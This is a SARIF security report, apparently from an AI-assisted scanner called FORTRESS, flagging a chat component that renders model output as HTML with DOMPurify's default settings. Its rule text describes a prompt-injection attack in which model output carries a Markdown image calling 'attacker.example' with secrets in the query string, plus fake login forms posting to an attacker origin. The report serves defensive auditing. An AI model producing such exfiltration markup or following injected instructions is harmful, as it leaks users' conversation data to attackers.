@@ -1,0 +1,84 @@
+{
+  "$schema": "https://docs.oasis-open.org/sarif/sarif/v2.1.0/errata01/os/schemas/sarif-schema-2.1.0.json",
+  "version": "2.1.0",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "FORTRESS",
+          "version": "2.0.0-alpha.1",
+          "informationUri": "https://github.com/MavProDev/claude-fortress",
+          "rules": [
+            {
+              "id": "fortress.llm.markdown-image-exfiltration",
+              "name": "fortress.llm.markdown-image-exfiltration",
+              "shortDescription": {
+                "text": "Model output rendered as HTML with remote images, links and forms allowed, so prompt injection can exfiltrate data with no click"
+              },
+              "fullDescription": {
+                "text": "Source: the assistant `content` prop is LLM output. An attacker can steer that output through prompt injection, for example a document, web page or tool result the model reads. Path: line 15 runs marked.parse(content), which turns Markdown such as `![x](https://attacker.example/c?d=<secret>)` into `<img src=\"https://attacker.example/c?d=...\">`. The HTML then goes to DOMPurify.sanitize with no config. Sink: line 16 puts it in the DOM via dangerouslySetInnerHTML. Why the guard fails: DOMPurify's default profile only removes script-capable markup. It keeps <img> with any http(s) src, <a href> to any http(s) origin, <form action=...> with <input>/<button>, and the inline `style` attribute. As soon as the message renders, the browser requests the attacker URL. The model can put conversation contents (earlier user messages, retrieved private data) into the query string, so data leaks without any user action. The same default profile also lets injected output draw a convincing fake login form, or a full-screen over\u2026"
+              },
+              "help": {
+                "text": "Source: the assistant `content` prop is LLM output. An attacker can steer that output through prompt injection, for example a document, web page or tool result the model reads. Path: line 15 runs marked.parse(content), which turns Markdown such as `![x](https://attacker.example/c?d=<secret>)` into `<img src=\"https://attacker.example/c?d=...\">`. The HTML then goes to DOMPurify.sanitize with no config. Sink: line 16 puts it in the DOM via dangerouslySetInnerHTML. Why the guard fails: DOMPurify's default profile only removes script-capable markup. It keeps <img> with any http(s) src, <a href> to any http(s) origin, <form action=...> with <input>/<button>, and the inline `style` attribute. As soon as the message renders, the browser requests the attacker URL. The model can put conversation contents (earlier user messages, retrieved private data) into the query string, so data leaks without any user action. The same default profile also lets injected output draw a convincing fake login form, or a full-screen overlay using position:fixed in a style attribute, that posts to an attacker origin. The code has no URL or domain allowlist for images and links, no FORBID_TAGS/FORBID_ATTR, and no ALLOWED_URI_REGEXP. Note that script-based XSS itself is blocked by DOMPurify. The weakness is remote resource and form content in untrusted model output (OWASP LLM10 Improper Output Handling).",
+                "markdown": "Source: the assistant `content` prop is LLM output. An attacker can steer that output through prompt injection, for example a document, web page or tool result the model reads. Path: line 15 runs marked.parse(content), which turns Markdown such as `![x](https://attacker.example/c?d=<secret>)` into `<img src=\"https://attacker.example/c?d=...\">`. The HTML then goes to DOMPurify.sanitize with no config. Sink: line 16 puts it in the DOM via dangerouslySetInnerHTML. Why the guard fails: DOMPurify's default profile only removes script-capable markup. It keeps <img> with any http(s) src, <a href> to any http(s) origin, <form action=...> with <input>/<button>, and the inline `style` attribute. As soon as the message renders, the browser requests the attacker URL. The model can put conversation contents (earlier user messages, retrieved private data) into the query string, so data leaks without any user action. The same default profile also lets injected output draw a convincing fake login form, or a full-screen overlay using position:fixed in a style attribute, that posts to an attacker origin. The code has no URL or domain allowlist for images and links, no FORBID_TAGS/FORBID_ATTR, and no ALLOWED_URI_REGEXP. Note that script-based XSS itself is blocked by DOMPurify. The weakness is remote resource and form content in untrusted model output (OWASP LLM10 Improper Output Handling)."
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-201"
+                ],
+                "precision": "medium",
+                "security-severity": "2.3"
+              }
+            }
+          ],
+          "semanticVersion": "2.0.0-alpha.1"
+        }
+      },
+      "results": [
+        {
+          "ruleId": "fortress.llm.markdown-image-exfiltration",
+          "ruleIndex": 0,
+          "level": "note",
+          "message": {
+            "text": "Model output rendered as HTML with remote images, links and forms allowed, so prompt injection can exfiltrate data with no click"
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "src/ChatMessage.tsx"
+                },
+                "region": {
+                  "startLine": 15,
+                  "startColumn": 3,
+                  "endLine": 16,
+                  "endColumn": 87
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "fortressFinding/v1": "abf688d58df3198c554c1e35e9969cdae602651cd797bab6e356f41330fcf8de"
+          },
+          "properties": {
+            "fortress/id": "FTR-0001",
+            "fortress/verdict": "confirmed",
+            "fortress/confidence": "medium",
+            "fortress/reRunStatus": "new",
+            "fortress/cvssVector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:L/VI:L/VA:N/SC:N/SI:N/SA:N",
+            "fortress/cvssScore": 2.3,
+            "fortress/cvssSeverity": "Low"
+          }
+        }
+      ],
+      "properties": {
+        "fortress/limitations": [
+          "Findings come from AI-assisted static review plus any ingested scanner results; review is nondeterministic and may miss issues. A clean result is not proof of absence.",
+          "CVSS and AIVSS values are computed by scripts from vectors a model proposed; vectors marked values_assigned_by=model need human confirmation before publication.",
+          "Regions span whole source lines; columns are not narrowed to the exact expression."
+        ]
+      }
+    }
+  ]
+}
